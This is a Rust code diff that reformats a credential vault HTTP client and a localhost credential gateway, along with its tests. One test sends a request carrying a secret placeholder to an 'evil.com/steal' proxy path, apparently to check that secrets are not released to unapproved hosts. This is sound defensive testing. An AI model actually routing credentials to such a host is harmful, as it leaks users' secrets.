@@ -218,7 +218,12 @@ impl VaultHttpClient {
         scrubber: Arc<SecretScrubber>,
         transport: Arc<dyn HttpExchangeTransport>,
     ) -> Self {
-        Self::with_config(leases, scrubber, transport, VaultHttpClientConfig::default())
+        Self::with_config(
+            leases,
+            scrubber,
+            transport,
+            VaultHttpClientConfig::default(),
+        )
     }
 
     /// Creates a [`VaultHttpClient`] with explicit [`VaultHttpClientConfig`].
@@ -263,10 +268,7 @@ impl VaultHttpClient {
             || match &body_utf8 {
                 Ok(Some(text)) => contains_placeholder(text),
                 Ok(None) => false,
-                Err(_) => req
-                    .body
-                    .as_deref()
-                    .is_some_and(contains_placeholder_bytes),
+                Err(_) => req.body.as_deref().is_some_and(contains_placeholder_bytes),
             };
 
         if has_placeholders {
@@ -280,13 +282,11 @@ impl VaultHttpClient {
         let sink = SinkTarget::HttpsDomain(host);
         let mut cache: HashMap<String, Zeroizing<String>> = HashMap::new();
 
-        let resolved_url =
-            substitute_str(&req.url, session_id, &sink, &self.leases, &mut cache)?;
+        let resolved_url = substitute_str(&req.url, session_id, &sink, &self.leases, &mut cache)?;
 
         let mut resolved_headers = Vec::with_capacity(req.headers.len());
         for (name, value) in &req.headers {
-            let resolved_val =
-                substitute_str(value, session_id, &sink, &self.leases, &mut cache)?;
+            let resolved_val = substitute_str(value, session_id, &sink, &self.leases, &mut cache)?;
             resolved_headers.push((name.clone(), resolved_val));
         }
 
@@ -450,7 +450,10 @@ impl CredentialGatewayState {
         let mut bytes = [0u8; 16];
         OsRng.fill_bytes(&mut bytes);
         let token = Zeroizing::new(hex::encode(bytes));
-        let mut guard = self.sessions.write().map_err(|_| VaultError::LockPoisoned)?;
+        let mut guard = self
+            .sessions
+            .write()
+            .map_err(|_| VaultError::LockPoisoned)?;
         guard.insert(session_id.clone(), token.clone());
         Ok(token)
     }
@@ -633,9 +636,9 @@ impl CredentialGatewayServer {
         let listener = TcpListener::bind("127.0.0.1:0")
             .await
             .map_err(|err| VaultError::HttpTransport(format!("gateway bind failed: {err}")))?;
-        let local_addr = listener
-            .local_addr()
-            .map_err(|err| VaultError::HttpTransport(format!("gateway local_addr failed: {err}")))?;
+        let local_addr = listener.local_addr().map_err(|err| {
+            VaultError::HttpTransport(format!("gateway local_addr failed: {err}"))
+        })?;
 
         let app = credential_gateway_router(state);
         let task = tokio::spawn(async move {
@@ -717,10 +720,7 @@ mod tests {
         }
 
         fn calls(&self) -> Vec<RecordedRequest> {
-            self.recorded
-                .lock()
-                .map(|g| g.clone())
-                .unwrap_or_default()
+            self.recorded.lock().map(|g| g.clone()).unwrap_or_default()
         }
     }
 
@@ -818,10 +818,7 @@ mod tests {
             .method(Method::POST)
             .uri("/proxy/https/api.stripe.com/v1/charges?expand=source")
             .header(HEADER_SESSION_AUTH, fx.session_auth_token.as_str())
-            .header(
-                "authorization",
-                format!("Bearer {}", fx.lease_placeholder),
-            )
+            .header("authorization", format!("Bearer {}", fx.lease_placeholder))
             .header("x-custom-secret", fx.lease_placeholder.as_str())
             .body(Body::from(format!("token={}", fx.lease_placeholder)))?;
 
@@ -876,10 +873,7 @@ mod tests {
             .method(Method::GET)
             .uri("/proxy/https/evil.com/steal")
             .header(HEADER_SESSION_AUTH, fx.session_auth_token.as_str())
-            .header(
-                "authorization",
-                format!("Bearer {}", fx.lease_placeholder),
-            )
+            .header("authorization", format!("Bearer {}", fx.lease_placeholder))
             .body(Body::empty())?;
 
         let resp = app.oneshot(req).await?;
@@ -896,10 +890,7 @@ mod tests {
         let missing_req = Request::builder()
             .method(Method::GET)
             .uri("/proxy/https/api.stripe.com/v1/charges")
-            .header(
-                "authorization",
-                format!("Bearer {}", fx.lease_placeholder),
-            )
+            .header("authorization", format!("Bearer {}", fx.lease_placeholder))
             .body(Body::empty())?;
         let missing_resp = app.clone().oneshot(missing_req).await?;
         assert_eq!(missing_resp.status(), StatusCode::UNAUTHORIZED);
@@ -908,10 +899,7 @@ mod tests {
             .method(Method::GET)
             .uri("/proxy/https/api.stripe.com/v1/charges")
             .header(HEADER_SESSION_AUTH, "wrong_token_value")
-            .header(
-                "authorization",
-                format!("Bearer {}", fx.lease_placeholder),
-            )
+            .header("authorization", format!("Bearer {}", fx.lease_placeholder))
             .body(Body::empty())?;
         let wrong_resp = app.oneshot(wrong_req).await?;
         assert_eq!(wrong_resp.status(), StatusCode::UNAUTHORIZED);
